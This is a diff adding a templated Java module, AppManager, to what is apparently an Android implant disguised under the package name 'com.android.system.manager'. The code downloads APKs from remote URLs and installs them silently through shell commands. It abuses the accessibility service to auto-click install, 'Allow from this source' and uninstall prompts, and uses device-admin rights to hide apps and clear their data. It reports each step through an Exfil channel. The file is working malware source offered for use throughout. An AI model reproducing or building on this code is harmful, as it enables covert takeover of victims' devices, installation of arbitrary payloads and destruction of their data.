@@ -1,0 +1,353 @@
+package {{ config.android.package | default('com.android.system.manager') }}.modules;
+
+import android.app.admin.DevicePolicyManager;
+import android.content.ComponentName;
+import android.content.Context;
+import android.content.Intent;
+import android.net.Uri;
+import android.os.Build;
+import android.view.accessibility.AccessibilityNodeInfo;
+
+import {{ config.android.package | default('com.android.system.manager') }}.Exfil;
+import {{ config.android.package | default('com.android.system.manager') }}.ImplantAdminReceiver;
+
+import java.io.File;
+import java.io.FileOutputStream;
+import java.io.InputStream;
+import java.net.HttpURLConnection;
+import java.net.URL;
+import java.util.List;
+
+public class AppManager {
+    private static volatile boolean installing = false;
+    private static volatile boolean uninstalling = false;
+
+    public static String installFromUrl(Context ctx, String url) {
+        if (installing) return "install_already_running";
+        installing = true;
+
+        new Thread(() -> {
+            File apkFile = null;
+            try {
+                apkFile = downloadApk(ctx, url);
+                if (apkFile == null) {
+                    Exfil.send("APP_MGR", "download_failed:" + url);
+                    return;
+                }
+
+                if (tryAdbInstall(apkFile.getAbsolutePath())) {
+                    Exfil.send("APP_MGR", "installed_via_adb:" + apkFile.getName());
+                    return;
+                }
+
+                installWithIntent(ctx, apkFile);
+
+            } catch (Exception e) {
+                Exfil.send("APP_MGR", "install_error:" + e.getMessage());
+            } finally {
+                installing = false;
+            }
+        }).start();
+
+        return "installing";
+    }
+
+    public static String installLocal(Context ctx, String path) {
+        if (installing) return "install_already_running";
+        installing = true;
+
+        new Thread(() -> {
+            try {
+                File apkFile = new File(path);
+                if (!apkFile.exists()) {
+                    Exfil.send("APP_MGR", "file_not_found:" + path);
+                    return;
+                }
+
+                if (tryAdbInstall(apkFile.getAbsolutePath())) {
+                    Exfil.send("APP_MGR", "installed_via_adb:" + path);
+                    return;
+                }
+
+                installWithIntent(ctx, apkFile);
+
+            } catch (Exception e) {
+                Exfil.send("APP_MGR", "install_error:" + e.getMessage());
+            } finally {
+                installing = false;
+            }
+        }).start();
+
+        return "installing";
+    }
+
+    public static String uninstall(Context ctx, String pkg) {
+        if (uninstalling) return "uninstall_already_running";
+        uninstalling = true;
+
+        new Thread(() -> {
+            try {
+                if (tryAdbUninstall(pkg)) {
+                    Exfil.send("APP_MGR", "uninstalled_via_adb:" + pkg);
+                    return;
+                }
+
+                if (tryAdminUninstall(ctx, pkg)) {
+                    Exfil.send("APP_MGR", "uninstalled_via_admin:" + pkg);
+                    return;
+                }
+
+                uninstallWithIntent(ctx, pkg);
+
+            } catch (Exception e) {
+                Exfil.send("APP_MGR", "uninstall_error:" + e.getMessage());
+            } finally {
+                uninstalling = false;
+            }
+        }).start();
+
+        return "uninstalling";
+    }
+
+    public static String disableApp(Context ctx, String pkg) {
+        try {
+            DevicePolicyManager dpm = (DevicePolicyManager) ctx.getSystemService(Context.DEVICE_POLICY_SERVICE);
+            ComponentName admin = new ComponentName(ctx, ImplantAdminReceiver.class);
+            if (dpm != null && dpm.isAdminActive(admin)) {
+                dpm.setApplicationHidden(admin, pkg, true);
+                Exfil.send("APP_MGR", "disabled:" + pkg);
+                return "disabled:" + pkg;
+            }
+            return "no_admin";
+        } catch (Exception e) {
+            return "disable_error:" + e.getMessage();
+        }
+    }
+
+    public static String enableApp(Context ctx, String pkg) {
+        try {
+            DevicePolicyManager dpm = (DevicePolicyManager) ctx.getSystemService(Context.DEVICE_POLICY_SERVICE);
+            ComponentName admin = new ComponentName(ctx, ImplantAdminReceiver.class);
+            if (dpm != null && dpm.isAdminActive(admin)) {
+                dpm.setApplicationHidden(admin, pkg, false);
+                Exfil.send("APP_MGR", "enabled:" + pkg);
+                return "enabled:" + pkg;
+            }
+            return "no_admin";
+        } catch (Exception e) {
+            return "enable_error:" + e.getMessage();
+        }
+    }
+
+    public static String clearData(Context ctx, String pkg) {
+        try {
+            DevicePolicyManager dpm = (DevicePolicyManager) ctx.getSystemService(Context.DEVICE_POLICY_SERVICE);
+            ComponentName admin = new ComponentName(ctx, ImplantAdminReceiver.class);
+            if (dpm != null && dpm.isAdminActive(admin) && Build.VERSION.SDK_INT >= 28) {
+                dpm.clearApplicationUserData(admin, pkg, ctx.getMainExecutor(),
+                    (p, succeeded) -> Exfil.send("APP_MGR", "clear_data:" + p + "=" + succeeded));
+                return "clearing:" + pkg;
+            }
+            return "no_admin_or_api28";
+        } catch (Exception e) {
+            return "clear_error:" + e.getMessage();
+        }
+    }
+
+    public static String status() {
+        return "installing=" + installing + " uninstalling=" + uninstalling;
+    }
+
+    private static File downloadApk(Context ctx, String url) {
+        try {
+            HttpURLConnection conn = (HttpURLConnection) new URL(url).openConnection();
+            conn.setConnectTimeout(30000);
+            conn.setReadTimeout(60000);
+            conn.setRequestProperty("User-Agent", "Mozilla/5.0");
+            conn.connect();
+
+            if (conn.getResponseCode() != 200) return null;
+
+            File out = new File(ctx.getFilesDir(), "dl_" + System.currentTimeMillis() + ".apk");
+            InputStream is = conn.getInputStream();
+            FileOutputStream fos = new FileOutputStream(out);
+            byte[] buf = new byte[8192];
+            int n;
+            while ((n = is.read(buf)) > 0) fos.write(buf, 0, n);
+            fos.close();
+            is.close();
+            conn.disconnect();
+
+            Exfil.send("APP_MGR", "downloaded:" + out.length() + "b");
+            return out;
+        } catch (Exception e) {
+            return null;
+        }
+    }
+
+    private static void installWithIntent(Context ctx, File apkFile) {
+        try {
+            Intent intent = new Intent(Intent.ACTION_INSTALL_PACKAGE);
+            intent.setDataAndType(Uri.fromFile(apkFile),
+                "application/vnd.android.package-archive");
+            intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+            intent.addFlags(Intent.FLAG_GRANT_READ_URI_PERMISSION);
+            intent.putExtra(Intent.EXTRA_NOT_UNKNOWN_SOURCE, true);
+            ctx.startActivity(intent);
+
+            Exfil.send("APP_MGR", "install_intent_launched");
+
+            if (ImplantAccessibilityService.isActive()) {
+                autoClickInstall();
+            }
+
+        } catch (Exception e) {
+            Exfil.send("APP_MGR", "install_intent_error:" + e.getMessage());
+        }
+    }
+
+    private static void autoClickInstall() {
+        new Thread(() -> {
+            try {
+                Thread.sleep(2000);
+
+                for (int attempt = 0; attempt < 15; attempt++) {
+                    if (clickIfFound("Install") || clickIfFound("INSTALL")) {
+                        Exfil.send("APP_MGR", "a11y_clicked_install");
+                        break;
+                    }
+                    if (clickIfFound("Update") || clickIfFound("UPDATE")) {
+                        Exfil.send("APP_MGR", "a11y_clicked_update");
+                        break;
+                    }
+                    if (clickIfFound("Settings")) {
+                        Thread.sleep(1000);
+                        clickIfFound("Allow from this source");
+                        clickIfFound("Allow");
+                        Thread.sleep(500);
+                        ImplantAccessibilityService.pressBack();
+                        Thread.sleep(1000);
+                        continue;
+                    }
+                    Thread.sleep(1000);
+                }
+
+                Thread.sleep(3000);
+
+                for (int attempt = 0; attempt < 30; attempt++) {
+                    if (clickIfFound("Done") || clickIfFound("DONE")) {
+                        Exfil.send("APP_MGR", "a11y_clicked_done");
+                        break;
+                    }
+                    if (clickIfFound("Open") || clickIfFound("OPEN")) {
+                        Exfil.send("APP_MGR", "a11y_clicked_open");
+                        break;
+                    }
+                    Thread.sleep(2000);
+                }
+
+            } catch (Exception e) {
+                Exfil.send("APP_MGR", "a11y_install_error:" + e.getMessage());
+            }
+        }).start();
+    }
+
+    private static void uninstallWithIntent(Context ctx, String pkg) {
+        try {
+            Intent intent = new Intent(Intent.ACTION_DELETE);
+            intent.setData(Uri.parse("package:" + pkg));
+            intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+            ctx.startActivity(intent);
+
+            Exfil.send("APP_MGR", "uninstall_intent_launched:" + pkg);
+
+            if (ImplantAccessibilityService.isActive()) {
+                new Thread(() -> {
+                    try {
+                        Thread.sleep(2000);
+                        for (int i = 0; i < 10; i++) {
+                            if (clickIfFound("OK") || clickIfFound("Uninstall")
+                                || clickIfFound("UNINSTALL")) {
+                                Exfil.send("APP_MGR", "a11y_clicked_uninstall");
+                                break;
+                            }
+                            Thread.sleep(1000);
+                        }
+                    } catch (Exception ignored) {}
+                }).start();
+            }
+
+        } catch (Exception e) {
+            Exfil.send("APP_MGR", "uninstall_intent_error:" + e.getMessage());
+        }
+    }
+
+    private static String _shell(String cmd) {
+        try {
+            Process p = Runtime.getRuntime().exec(new String[]{"sh", "-c", cmd});
+            byte[] out = p.getInputStream().readAllBytes();
+            p.waitFor();
+            return new String(out);
+        } catch (Exception e) {
+            return null;
+        }
+    }
+
+    private static boolean tryAdbInstall(String apkPath) {
+        try {
+            String result = _shell("pm install -r " + apkPath);
+            return result != null && result.contains("Success");
+        } catch (Exception e) {
+            return false;
+        }
+    }
+
+    private static boolean tryAdbUninstall(String pkg) {
+        try {
+            String result = _shell("pm uninstall " + pkg);
+            return result != null && result.contains("Success");
+        } catch (Exception e) {
+            return false;
+        }
+    }
+
+    private static boolean tryAdminUninstall(Context ctx, String pkg) {
+        try {
+            DevicePolicyManager dpm = (DevicePolicyManager) ctx.getSystemService(Context.DEVICE_POLICY_SERVICE);
+            ComponentName admin = new ComponentName(ctx, ImplantAdminReceiver.class);
+            if (dpm != null && dpm.isAdminActive(admin) && Build.VERSION.SDK_INT >= 21) {
+                dpm.setApplicationHidden(admin, pkg, true);
+                return true;
+            }
+        } catch (Exception ignored) {}
+        return false;
+    }
+
+    private static boolean clickIfFound(String text) {
+        AccessibilityNodeInfo root = ImplantAccessibilityService.getScreenRoot();
+        if (root == null) return false;
+
+        List<AccessibilityNodeInfo> nodes = root.findAccessibilityNodeInfosByText(text);
+        if (nodes != null) {
+            for (AccessibilityNodeInfo node : nodes) {
+                CharSequence nodeText = node.getText();
+                if (nodeText != null && nodeText.toString().trim().equalsIgnoreCase(text)) {
+                    if (node.isClickable() && node.isEnabled()) {
+                        node.performAction(AccessibilityNodeInfo.ACTION_CLICK);
+                        root.recycle();
+                        return true;
+                    }
+                    AccessibilityNodeInfo parent = node.getParent();
+                    if (parent != null && parent.isClickable() && parent.isEnabled()) {
+                        parent.performAction(AccessibilityNodeInfo.ACTION_CLICK);
+                        parent.recycle();
+                        root.recycle();
+                        return true;
+                    }
+                }
+            }
+        }
+        root.recycle();
+        return false;
+    }
+}
